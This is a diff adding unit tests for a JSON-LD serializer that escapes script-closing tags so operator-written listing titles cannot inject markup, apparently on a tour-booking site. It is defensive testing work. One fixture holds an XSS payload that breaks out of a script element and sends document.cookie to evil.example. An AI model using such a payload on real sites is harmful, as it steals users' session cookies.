@@ -5,6 +5,7 @@ import {
   experienceJsonLd,
   formatPrice,
   organisationJsonLd,
+  serialiseJsonLd,
 } from './structured-data';
 import {
   DEFAULT_LOCALE,
@@ -285,5 +286,35 @@ describe('robots.txt', () => {
     expect(robots).toContain('Disallow: /');
     expect(robots).not.toContain('Allow: /');
     expect(robots).not.toContain('Sitemap:');
+  });
+});
+
+describe('serialiseJsonLd', () => {
+  // The field an operator writes. A listing title is free text, reviewed by a
+  // human who is checking whether the experience is real — not whether it
+  // closes a script element.
+  const hostile = {
+    '@type': 'Product',
+    name: 'Riad tour</script><script>fetch("https://evil.example/"+document.cookie)</script>',
+  };
+
+  it('leaves no closing script tag for an HTML parser to find', () => {
+    const out = serialiseJsonLd(hostile);
+
+    // The whole point: the block cannot be terminated early, so nothing after
+    // it is ever parsed as markup.
+    expect(out).not.toContain('</script>');
+    expect(out).not.toContain('<');
+  });
+
+  it('still parses back to exactly what went in', () => {
+    // Escaping that changed the data would be a different bug — the rich
+    // result has to describe the page it is on.
+    expect(JSON.parse(serialiseJsonLd(hostile))).toEqual(hostile);
+  });
+
+  it('round-trips ordinary content untouched', () => {
+    const plain = { name: 'Balade en médina', description: 'Trois heures à pied.' };
+    expect(JSON.parse(serialiseJsonLd(plain))).toEqual(plain);
   });
 });
